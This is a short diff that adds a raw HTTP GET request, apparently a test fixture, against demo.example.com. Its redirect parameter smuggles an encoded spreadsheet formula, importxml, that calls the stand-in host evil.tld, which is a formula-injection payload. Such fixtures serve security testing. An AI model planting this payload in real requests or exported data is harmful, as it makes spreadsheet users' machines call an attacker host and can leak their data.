@@ -1,0 +1,4 @@
+GET /a?redirect=%3Dimportxml(\u0022http://evil.tld\u0022,\u0022//x\u0022) HTTP/1.1
+Host: demo.example.com
+Connection: close
+
